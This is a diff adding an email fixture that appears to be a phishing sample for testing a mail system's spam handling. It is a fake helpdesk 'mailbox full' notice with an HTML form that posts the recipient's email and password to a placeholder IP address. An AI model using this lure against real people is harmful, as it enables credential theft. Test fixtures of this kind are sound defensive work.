@@ -1,0 +1,9 @@
+From: IT Helpdesk <helpdesk@mail-admin-portal.example>
+To: hello@batmail.example
+Subject: Action required: mailbox storage
+Message-ID: <spam-mailbox-quota@fixtures.batmail.example>
+Date: Mon, 07 Dec 2026 09:15:00 +0000
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<p>Your mailbox is full and new mail will be held.</p><form action="http://203.0.113.24/collect" method="post"><input name="email"><input name="password" type="password"><button>Validate your mailbox</button></form><p><a href="http://203.0.113.24/q">Increase quota</a></p>
